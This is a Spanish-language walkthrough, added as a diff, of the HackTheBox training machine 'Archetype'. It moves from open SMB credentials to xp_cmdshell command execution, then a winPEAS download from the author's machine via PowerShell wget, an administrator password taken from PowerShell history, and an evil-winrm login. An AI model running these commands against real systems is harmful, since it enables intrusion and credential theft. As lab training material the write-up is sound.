@@ -1,0 +1,362 @@
+---
+titulo: "Archetype"
+plataforma: HackTheBox
+dificultad: Muy fácil
+so: Windows
+fecha: 2026-12-22
+tecnicas:
+  - Escaneo de puertos
+  - SMB
+  - Acceso anónimo
+  - MSSQL
+  - WinRM
+resumen: "Máquina Windows con un recurso SMB abierto sin contraseña que guarda las credenciales de la cuenta de servicio de SQL Server. Con ellas, xp_cmdshell da ejecución de comandos, y el historial de PowerShell de esa cuenta revela la contraseña del administrador."
+serie:
+  nombre: Starting Point
+  tier: 2
+borrador: false
+---
+
+Máquina del Tier 2 de Starting Point. Las preguntas guiadas (tasks) de HackTheBox aparecen plegadas en la
+sección donde se responden: intenta contestarlas antes de abrirlas.
+
+<Ruta
+  titulo="Camino seguido en Archetype, de la conexión a la flag de root"
+  pasos={[
+    { titulo: 'nmap', detalle: 'SMB (445), SQL Server 2017 (1433) y WinRM (5985)' },
+    { titulo: 'SMB sin contraseña', detalle: 'El recurso backups guarda prod.dtsConfig con las credenciales de sql_svc' },
+    { titulo: 'mssqlclient + xp_cmdshell', detalle: 'Comandos de Windows como sql_svc desde SQL Server' },
+    { titulo: 'winPEAS', detalle: 'El historial de PowerShell de sql_svc tiene la contraseña de administrator' },
+    { titulo: 'evil-winrm', detalle: 'Consola de PowerShell como administrator por WinRM', meta: true },
+  ]}
+/>
+
+> La IP `10.129.95.187` es la que tenía la máquina en mi sesión; a ti te saldrá otra. También uso mi IP de
+> VPN `10.10.15.236`: la tuya será distinta.
+
+## Reconocimiento
+
+Primero compruebo que la máquina responde:
+
+<Cmd c="ping 10.129.95.187" notas={{ "10.129.95.187": "IP de la máquina objetivo." }} />
+
+```text
+64 bytes from 10.129.95.187: icmp_seq=1 ttl=127 time=7.57 ms
+64 bytes from 10.129.95.187: icmp_seq=2 ttl=127 time=8.05 ms
+```
+
+El `ttl=127` ya apunta a Windows: Windows suele enviar sus paquetes con un TTL inicial de 128 (Linux, con
+64), y el salto de la VPN le resta uno.
+
+Después busco los puertos abiertos, qué servicio y versión hay detrás de cada uno, y paso los scripts por
+defecto de nmap:
+
+<Cmd c="nmap -sCV 10.129.95.187" notas={{ "10.129.95.187": "IP de la máquina objetivo." }} />
+
+```text
+Not shown: 995 closed tcp ports (conn-refused)
+PORT     STATE SERVICE      VERSION
+135/tcp  open  msrpc        Microsoft Windows RPC
+139/tcp  open  netbios-ssn  Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds Windows Server 2019 Standard 17763 microsoft-ds
+1433/tcp open  ms-sql-s     Microsoft SQL Server 2017 14.00.1000.00; RTM
+| ms-sql-ntlm-info:
+|   10.129.95.187:1433:
+|     Target_Name: ARCHETYPE
+|     NetBIOS_Computer_Name: ARCHETYPE
+|_    Product_Version: 10.0.17763
+5985/tcp open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+
+Host script results:
+| smb-os-discovery:
+|   OS: Windows Server 2019 Standard 17763 (Windows Server 2019 Standard 6.3)
+|   Computer name: Archetype
+|_  Workgroup: WORKGROUP\x00
+| smb-security-mode:
+|   account_used: guest
+|   authentication_level: user
+|_  message_signing: disabled (dangerous, but default)
+```
+
+Un Windows Server 2019 llamado **ARCHETYPE** con:
+
+- **135, 139 y 445**: RPC y SMB, los puertos típicos de un Windows que comparte carpetas.
+- **1433**: **Microsoft SQL Server 2017**, una base de datos.
+- **5985**: nmap lo marca como `http`, pero es **WinRM** (Windows Remote Management), la administración
+  remota de Windows por PowerShell, que va sobre HTTP.
+
+Además, el script de SMB ha entrado con la cuenta `guest`: buena señal de que SMB acepta conexiones sin
+contraseña.
+
+<Pista titulo="Tarea 1 · ¿Qué puerto TCP aloja un servidor de bases de datos?">
+  **1433**.
+</Pista>
+
+## Enumeración
+
+### Recursos compartidos por SMB
+
+Pido la lista de recursos compartidos. smbclient pide contraseña y la dejo vacía pulsando Enter (con `-N`
+no la habría pedido):
+
+<Cmd c="smbclient -L 10.129.95.187" notas={{ "10.129.95.187": "Servidor del que se listan los recursos." }} />
+
+```text
+	Sharename       Type      Comment
+	---------       ----      -------
+	ADMIN$          Disk      Remote Admin
+	backups         Disk
+	C$              Disk      Default share
+	IPC$            IPC       Remote IPC
+```
+
+Los que acaban en `$` son los recursos administrativos que Windows crea por defecto. El único que ha creado
+alguien a mano es **backups**.
+
+<Pista titulo="Tarea 2 · ¿Cómo se llama el recurso compartido no administrativo disponible por SMB?">
+  **backups**.
+</Pista>
+
+### El recurso backups
+
+Me conecto a él sin contraseña. La ruta del recurso ya lleva dentro el servidor, así que no hace falta
+poner la IP aparte (en mi primer intento la puse delante y smbclient se quejó de que al «servicio» le
+faltaban barras):
+
+<Cmd c="smbclient //10.129.95.187/backups -N" notas={{ "//10.129.95.187/backups": "Recurso backups del servidor." }} />
+
+```text
+smb: \> ls
+  .                                   D        0  Mon Jan 20 07:20:57 2020
+  ..                                  D        0  Mon Jan 20 07:20:57 2020
+  prod.dtsConfig                     AR      609  Mon Jan 20 07:23:02 2020
+
+smb: \> get prod.dtsConfig
+getting file \prod.dtsConfig of size 609 as prod.dtsConfig
+```
+
+Un solo archivo. Lo descargo con `get`, salgo y lo leo en mi máquina:
+
+<Cmd c="cat prod.dtsConfig" notas={{ "prod.dtsConfig": "Archivo descargado del recurso backups." }} />
+
+```text
+<DTSConfiguration>
+    <Configuration ConfiguredType="Property" Path="\Package.Connections[Destination].Properties[ConnectionString]" ValueType="String">
+        <ConfiguredValue>Data Source=.;Password=M3g4c0rp123;User ID=ARCHETYPE\sql_svc;Initial Catalog=Catalog;Provider=SQLNCLI10.1;Persist Security Info=True;Auto Translate=False;</ConfiguredValue>
+    </Configuration>
+</DTSConfiguration>
+```
+
+`.dtsConfig` es un archivo de configuración de **SSIS** (SQL Server Integration Services). No guarda una
+base de datos, sino **cómo conectarse** a ella: una cadena de conexión.
+
+- `Data Source=.`: el servidor es el propio equipo.
+- `User ID=ARCHETYPE\sql_svc`: el usuario. El `ARCHETYPE\` delante indica que es una **cuenta de
+  Windows** del equipo ARCHETYPE, no un usuario interno de SQL Server.
+- `Password=M3g4c0rp123`: su contraseña, en texto claro.
+
+<Pista titulo="Tarea 3 · ¿Cuál es la contraseña que aparece en el archivo del recurso SMB?">
+  **M3g4c0rp123**.
+</Pista>
+
+## Acceso inicial
+
+### Conexión a SQL Server con Impacket
+
+Para hablar con SQL Server desde Linux uso **Impacket**, una colección de scripts en Python para los
+protocolos de Windows. El de MSSQL es `mssqlclient.py`, que en Parrot (y Kali) se instala como
+`impacket-mssqlclient`. Como `sql_svc` es una cuenta de Windows, hay que pedirle la autenticación de
+Windows; sin ella intentaría entrar con un usuario propio de SQL Server y fallaría:
+
+<Cmd c="impacket-mssqlclient ARCHETYPE/sql_svc:M3g4c0rp123@10.129.95.187 -windows-auth" notas={{ "ARCHETYPE/sql_svc:M3g4c0rp123@10.129.95.187": "Dominio (aquí, el nombre del equipo), usuario, contraseña y servidor." }} />
+
+```text
+[*] Encryption required, switching to TLS
+[*] ACK: Result: 1 - Microsoft SQL Server (140 3232)
+[!] Press help for extra shell commands
+SQL (ARCHETYPE\sql_svc  dbo@master)>
+```
+
+Estoy dentro, y el prompt ya dice mucho: soy `dbo` (el dueño) de la base de sistema `master`.
+
+<Pista titulo="Tarea 4 · ¿Qué script de la colección Impacket sirve para conectarse con autenticación a un Microsoft SQL Server?">
+  **mssqlclient.py** (en Parrot y Kali se llama `impacket-mssqlclient`).
+</Pista>
+
+### xp_cmdshell: comandos de Windows desde SQL
+
+Con `help`, mssqlclient enseña sus órdenes propias. Entre ellas:
+
+```text
+    enable_xp_cmdshell         - you know what it means
+    disable_xp_cmdshell        - you know what it means
+    xp_cmdshell {cmd}          - executes cmd using xp_cmdshell
+```
+
+**xp_cmdshell** es un procedimiento almacenado extendido de SQL Server que ejecuta un comando del sistema
+operativo en un `cmd.exe` y devuelve su salida como filas. Viene desactivado por defecto porque es
+peligroso, pero con los privilegios que tengo puedo activarlo. Lo activo y compruebo con qué usuario se
+ejecutan los comandos:
+
+```text
+SQL (ARCHETYPE\sql_svc  dbo@master)> enable_xp_cmdshell
+INFO(ARCHETYPE): Line 185: Configuration option 'show advanced options' changed from 0 to 1. Run the RECONFIGURE statement to install.
+INFO(ARCHETYPE): Line 185: Configuration option 'xp_cmdshell' changed from 0 to 1. Run the RECONFIGURE statement to install.
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell whoami
+output
+-----------------
+archetype\sql_svc
+```
+
+Tengo **ejecución remota de comandos** como `archetype\sql_svc`.
+
+<Pista titulo="Tarea 5 · ¿Qué procedimiento almacenado extendido de Microsoft SQL Server sirve para abrir una consola de comandos de Windows?">
+  **xp_cmdshell**.
+</Pista>
+
+### La flag de usuario
+
+En Windows, los archivos de cada usuario están en `C:\Users\<usuario>\`. Miro el escritorio de `sql_svc`.
+Ojo: los comandos van a `cmd.exe`, no a PowerShell, así que se listan con `dir` y se leen con `type`
+(`Get-Content` es de PowerShell y aquí no funciona):
+
+```text
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell dir C:\Users\sql_svc\Desktop
+ Directory of C:\Users\sql_svc\Desktop
+
+02/25/2020  06:37 AM                32 user.txt
+
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell type C:\Users\sql_svc\Desktop\user.txt
+```
+
+<Pista titulo="Flag de usuario · Envía la flag que está en el escritorio del usuario sql_svc">
+  Está en `C:\Users\sql_svc\Desktop\user.txt`.
+</Pista>
+
+## Escalada de privilegios
+
+### Pasar winPEAS a la víctima
+
+Para buscar fallos de escalada en Windows uso **winPEAS**, de la suite PEASS (la versión de Linux es
+linPEAS). Revisa permisos, servicios, credenciales guardadas y mucho más. En Pwnbox ya viene instalado:
+
+<Cmd c={`find / -iname "winpeas*.exe" 2>/dev/null`} notas={{ "/": "Busca en todo el sistema de ficheros.", "winpeas*.exe": "Cualquier ejecutable de winPEAS." }} />
+
+```text
+/usr/share/peass/winpeas/winPEASx64.exe
+/usr/share/peass/winpeas/winPEASx86.exe
+/usr/share/peass/winpeas/winPEASany.exe
+```
+
+El programa está en mi máquina y tiene que llegar a la víctima. La forma más sencilla es convertir mi
+máquina en un servidor web y que la víctima se lo descargue. En una segunda terminal, desde la carpeta de
+winPEAS:
+
+<Cmd c="cd /usr/share/peass/winpeas/" notas={{ "/usr/share/peass/winpeas/": "Carpeta donde está winPEASx64.exe." }} />
+
+<Cmd c="python3 -m http.server 8000" notas={{ "http.server": "Servidor web sencillo de Python que sirve los archivos de la carpeta actual.", "8000": "Puerto en el que escucha." }} />
+
+Desde SQL, le pido a PowerShell que lo descargue de mi IP de VPN. `xp_cmdshell` arranca en
+`C:\Windows\system32`, donde `sql_svc` no puede escribir, así que lo guardo en su carpeta de descargas. En
+PowerShell, `wget` es un alias de `Invoke-WebRequest`:
+
+```text
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell powershell -c "wget http://10.10.15.236:8000/winPEASx64.exe -OutFile C:\Users\sql_svc\Downloads\winPEASx64.exe"
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell dir C:\Users\sql_svc\Downloads
+12/22/2026  10:49 AM        10,170,880 winPEASx64.exe
+```
+
+En la terminal del servidor Python aparece la petición de la víctima:
+
+```text
+10.129.95.187 - - [22/Dec/2026 13:49:00] "GET /winPEASx64.exe HTTP/1.1" 200 -
+```
+
+<Pista titulo="Tarea 6 · ¿Qué script sirve para buscar posibles caminos de escalada de privilegios en Windows?">
+  **winPEAS** (respuesta en HTB: winpeas).
+</Pista>
+
+### Ejecutar winPEAS y filtrar su salida
+
+winPEAS saca miles de líneas, y por `xp_cmdshell` no se leían bien. Así que vuelco la salida a un archivo
+(`notcolor` quita los códigos de color) y busco en él con `findstr`, el equivalente de `grep` en `cmd`:
+
+```text
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell "C:\Users\sql_svc\Downloads\winPEASx64.exe notcolor > C:\Users\sql_svc\Downloads\peas.txt"
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell findstr /i "history" C:\Users\sql_svc\Downloads\peas.txt
+    PS history file: C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+    PS history size: 79B
+```
+
+PowerShell guarda en ese archivo los comandos que escribe cada usuario, como `.bash_history` en Linux. Si
+alguien escribió una contraseña en un comando, ahí sigue.
+
+### El historial de PowerShell
+
+```text
+SQL (ARCHETYPE\sql_svc  dbo@master)> xp_cmdshell type C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+net.exe use T: \\Archetype\backups /user:administrator MEGACORP_4dm1n!!
+exit
+```
+
+Alguien que trabajaba con la cuenta `sql_svc` conectó el recurso `backups` como la unidad `T:` y escribió
+la contraseña de **administrator** directamente en el comando.
+
+<Pista titulo="Tarea 7 · ¿Qué archivo contiene la contraseña del administrador?">
+  **ConsoleHost_history.txt**.
+</Pista>
+
+### Entrar como administrador por WinRM
+
+Con usuario y contraseña de administrador, entro por el puerto 5985 (WinRM) con **evil-winrm**, que abre
+una consola de PowerShell remota. La contraseña va entre comillas simples porque en bash `!` es un
+carácter especial:
+
+<Cmd c="evil-winrm -i 10.129.95.187 -u administrator -p 'MEGACORP_4dm1n!!'" notas={{ "10.129.95.187": "IP de la máquina objetivo.", "administrator": "Usuario del historial de PowerShell.", "MEGACORP_4dm1n!!": "Contraseña del historial de PowerShell." }} />
+
+```text
+Evil-WinRM shell v3.5
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\Administrator\Documents>
+```
+
+Soy **administrator**.
+
+### La flag de root
+
+La consola empieza en `Documents`, y el escritorio está al lado, no dentro: `dir Desktop` falla, pero
+`..\Desktop` funciona. Aquí sí estoy en PowerShell, así que `ls` y `cat` sirven (son alias de
+`Get-ChildItem` y `Get-Content`):
+
+```text
+*Evil-WinRM* PS C:\Users\Administrator\Documents> cd ..\Desktop
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> ls
+
+Mode                LastWriteTime         Length Name
+----                -------------         ------ ----
+-ar---        2/25/2020   6:36 AM             32 root.txt
+
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> cat root.txt
+```
+
+<Pista titulo="Flag de root · Envía la flag que está en el escritorio del administrador">
+  Está en `C:\Users\Administrator\Desktop\root.txt`.
+</Pista>
+
+## Lecciones aprendidas
+
+- **Qué fallé:** en smbclient puse la IP suelta delante de la ruta del recurso, y no conocía `-N` (entré
+  pulsando Enter en la contraseña). Dentro de `xp_cmdshell` quise usar `Get-Content`, que es de
+  PowerShell y no de `cmd`. No sabía cómo pasar un archivo a la víctima, y la salida de winPEAS no se
+  leía hasta que la volqué a un archivo. Para entrar como administrador pensé en SSH, que ni estaba
+  abierto, en vez de WinRM. Y al final busqué `Desktop` dentro de `Documents`.
+- **Lo que enseña la máquina:** las credenciales en texto claro son el hilo de toda la máquina. Un recurso
+  SMB abierto a cualquiera guarda la contraseña de la cuenta de servicio de SQL Server; esa cuenta puede
+  activar `xp_cmdshell`, y su historial de PowerShell guarda la contraseña del administrador.
+- **Qué haré la próxima vez:** listar SMB con `-N` en cuanto vea el 445, leer cada archivo de
+  configuración buscando cadenas de conexión, distinguir si estoy en `cmd` o en PowerShell antes de
+  escribir comandos, revisar los historiales (`ConsoleHost_history.txt`, `.bash_history`) al conseguir un
+  usuario, y mirar qué puertos de administración remota (22, 3389, 5985) hay abiertos antes de elegir por
+  dónde entrar.
+
+{/* Redactado por Claude a partir de tus apuntes; revisa sobre todo las frases de "Lecciones aprendidas". */}
